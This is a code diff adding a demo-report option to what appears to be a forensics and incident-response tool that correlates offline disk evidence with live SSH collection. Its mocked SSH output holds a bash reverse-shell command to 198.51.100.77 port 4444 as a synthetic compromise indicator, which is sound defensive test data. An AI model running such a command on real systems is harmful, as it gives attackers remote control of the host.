@@ -133,6 +133,11 @@ def main() -> int:
         help="Optional path to also generate a raw ext4 disk image via mke2fs -d",
     )
     parser.add_argument("--size-mb", type=int, default=32, help="Disk image size in MiB (default: 32)")
+    parser.add_argument(
+        "--generate-demo-report",
+        default=None,
+        help="Optional directory to run full offline+live playbook correlation and export report.html + manifest.json",
+    )
     args = parser.parse_args()
 
     out_root = Path(args.output_dir).resolve()
@@ -142,6 +147,61 @@ def main() -> int:
     if args.ext4_image:
         img = build_ext4_image(out_root, Path(args.ext4_image), size_mb=args.size_mb)
         print(f"Built raw ext4 evidence disk image at: {img}")
+
+    if args.generate_demo_report:
+        import tempfile
+        from vestara.case.db import CaseWorkspace
+        from vestara.correlation.engine import CorrelationEngine
+        from vestara.evidence.verify import acquire_into_case, verify_evidence_image
+        from vestara.orchestrator.collectors.live_ssh.collector import LiveSshCollector
+        from vestara.orchestrator.playbook import load_playbook
+        from vestara.orchestrator.runner import PlaybookRunner
+        from vestara.reporting.report import export_case_report_package
+
+        repo_root = Path(__file__).resolve().parents[2]
+        tmp_case = Path(tempfile.mkdtemp(prefix="vestara-demo-case-"))
+        try:
+            raw_img = tmp_case / "suspect-disk.img"
+            raw_img.write_bytes(b"VESTARA-SYNTHETIC-EVIDENCE-IMAGE\n" * 1024)
+            ws, _ = CaseWorkspace.initialize(
+                tmp_case / "ws",
+                case_id="CASE-2026-CLO2-DEMO",
+                examiner="Abdul Haadi",
+                title="Compromised Debian Gateway (prod-gateway-01)",
+            )
+            acquire_into_case(
+                ws,
+                raw_img,
+                evidence_id="EV-DISK-001",
+                label="Gateway Root Disk Image",
+                actor="Abdul Haadi",
+            )
+            verify_evidence_image(ws, "EV-DISK-001", actor="Abdul Haadi")
+            runner = PlaybookRunner(ws)
+            runner.run_offline_playbook(
+                load_playbook(repo_root / "vestara" / "playbooks" / "disk-image-offline.yaml"),
+                out_root,
+                actor="Abdul Haadi",
+            )
+
+            def mock_ssh(ctype: str, cmd: str) -> bytes:
+                if ctype == "live_processes":
+                    return b"root 4112 0.1 0.2 12000 3200 ? S 08:13 0:00 /bin/bash -c /bin/bash -i >& /dev/tcp/198.51.100.77/4444 0>&1\n"
+                if ctype == "live_network_sockets":
+                    return b"tcp ESTAB 0 0 10.0.2.15:49222 198.51.100.77:4444 bash,pid=4112\n"
+                return b""
+
+            runner.run_live_ssh_playbook(
+                load_playbook(repo_root / "vestara" / "playbooks" / "linux-compromise-live.yaml"),
+                LiveSshCollector("root@10.0.2.15", command_runner=mock_ssh),
+                actor="Abdul Haadi",
+            )
+            CorrelationEngine(ws).run(actor="Abdul Haadi")
+            report_dir = Path(args.generate_demo_report).resolve()
+            export_case_report_package(ws, report_dir, actor="Abdul Haadi")
+            print(f"Exported signed demo report bundle at: {report_dir}")
+        finally:
+            shutil.rmtree(tmp_case, ignore_errors=True)
     return 0
 
 
